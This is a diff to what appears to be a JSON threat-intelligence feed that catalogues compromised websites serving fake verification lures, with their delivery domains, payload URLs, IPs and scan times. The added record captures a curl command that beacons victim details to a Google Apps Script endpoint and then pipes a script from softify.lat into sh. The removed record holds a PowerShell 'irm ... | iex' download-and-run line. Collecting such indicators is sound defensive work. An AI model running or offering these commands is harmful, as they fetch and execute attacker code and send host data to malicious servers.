@@ -1,5 +1,29 @@
 [
   {
+    "UrlDomain": "masjidassyahid.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer",
+      "script.google.com",
+      "softify.lat"
+    ],
+    "PayloadUrl": [
+      "https://softify.lat/u/8ecec3ba",
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/w/8ecec3ba"
+    ],
+    "IP": [
+      "77.37.53.62"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=ca59f090-638b-453f-961f-6251ed69abe6&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmasjidassyahid[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-08T08%3A01%3A41.231Z&lastShellAt=2026-12-08T08%3A01%3A41.231Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/u/8ecec3ba"
+    ],
+    "ReportId": "cmxeeuzdk05aq0omlki2ld2vm",
+    "ScannedAt": "2026-12-08T08:01:53.627000+00:00"
+  },
+  {
     "UrlDomain": "trending.co.id",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -8636,31 +8660,5 @@
     ],
     "ReportId": "cmx35bba20wca0omld1aabxsg",
     "ScannedAt": "2026-11-30T10:49:11.420000+00:00"
-  },
-  {
-    "UrlDomain": "mail.haltonmalayalees.org",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "162.241.219.101"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/94bc8b5c60e1af81",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=2460581feb1b93e0e60609fb54e6a75d37314e296e1c2afd&amp;_v=29933764",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/94bc8b5c60e1af81'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/94bc8b5c60e1af81"
-    ],
-    "ReportId": "cmx2zgs2t0w230omlo6lvut9c",
-    "ScannedAt": "2026-11-30T08:05:28.797000+00:00"
   }
 ]
